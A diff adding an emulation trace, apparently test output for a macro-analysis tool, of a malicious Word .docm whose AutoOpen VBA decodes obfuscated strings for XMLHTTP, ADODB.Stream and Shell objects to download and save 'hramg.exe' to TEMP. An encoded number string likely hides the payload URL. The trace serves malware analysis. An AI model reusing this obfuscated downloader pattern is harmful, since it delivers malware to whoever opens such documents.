@@ -1,0 +1,21 @@
+DOC:document                                     , Load              , opened Word macro-enabled document (.docm); container: OPC/OOXML ZIP package
+DOC:document                                     , RuntimeWarning    , summary warning: OPC package has no readable [Content_Types].xml; inferred Office format from part names
+DOC:document                                     , RuntimeWarning    , summary warning: ZIP central-directory parsing failed (invalid Zip archive: Invalid CDFH offset in EOCD); recovered entries from local file headers
+DOC:document                                     , EmulationFlow     , VBA source flow: exact; entrypoint: AutoOpen
+VBA:Module.bas:33::LoadBaseFile                  , PartialEvaluation , Split("2808312312312443132312312312443132312312312443024312312312441566312312312441269312312312441269312312312443213312312312443213312312312443213312312312441242312312312442619312312312442970312312312442970312312312442619312312312442943312312312442619312312312443078312312312442835312312312442619312312312443024312312312442619312312312442970312312312442619312312312443078312312312442727312312312442916312312312442916312312312442997312312312441242312312312442997312312312443078312312312442781312312312441269312312312442997312312312442889312312312443024312312312441539312312312441512312312312441485312312312442781312312312441485312312312443186", "31231231244")
+VBA:Module1.bas:106::SUBBUS2                     , StringValue       , SUBBUS2 -> "ROOHicroROOOHoft.XROOHLHTTPROOOOHAdodb.ROOOHtreaROOHROOOOHROOOHhell.ApplicationROOOOHWROOOHcript.ROOOHhellROOOOHProceROOOHROOOHROOOOHGeTROOOOHTeROOHPROOOOHTypeROOOOHopenROOOOHwriteROOOOHreROOOHponROOOHeBodyROOOOHROOOHavetofileROOOOH\\hramgROOOH.exe"
+VBA:Module.bas:34::LoadBaseFile                  , StringValue       , variablrName2 -> "ROOHicroROOOHoft.XROOHLHTTPROOOOHAdodb.ROOOHtreaROOHROOOOHROOOHhell.ApplicationROOOOHWROOOHcript.ROOOHhellROOOOHProceROOOHROOOHROOOOHGeTROOOOHTeROOHPROOOOHTypeROOOOHopenROOOOHwriteROOOOHreROOOHponROOOHeBodyROOOOHROOOHavetofileROOOOH\\hramgROOOH.exe"
+VBA:Module1.bas:162::SaveDocument                , FullEvaluation    , On Error GoTo { target: "ErrHandler" }
+VBA:Module1.bas:121::OpenDocument                , FullEvaluation    , On Error GoTo { target: "ErrHandler" }
+VBA:Module1.bas:124::OpenDocument                , PartialEvaluation , Split(variablrName2, "ROOOOH")
+VBA:Module1.bas:125::OpenDocument                , PartialEvaluation , trutrufast(1)
+VBA:Module1.bas:125::OpenDocument                , EnvEmulation      , CreateObject("CreateObject")
+VBA:Module1.bas:126::OpenDocument                , PartialEvaluation , trutrufast(2)
+VBA:Module1.bas:126::OpenDocument                , EnvEmulation      , CreateObject("CreateObject")
+VBA:Module1.bas:133::OpenDocument                , PartialEvaluation , trutrufast(0)
+VBA:Module1.bas:133::OpenDocument                , EnvEmulation      , CreateObject("CreateObject")
+VBA:Module1.bas:58::AbnormalWindup               , PartialEvaluation , trutrufast(3)
+VBA:Module1.bas:58::AbnormalWindup               , EnvEmulation      , CreateObject("CreateObject")
+VBA:Module1.bas:59::AbnormalWindup               , PartialEvaluation , trutrufast(4)
+VBA:Module1.bas:59::AbnormalWindup               , PartialEvaluation , Object(CreateObject).Environment(trutrufast(4))
+VBA:Module1.bas:61::AbnormalWindup               , PartialEvaluation , FOR bounds unresolved
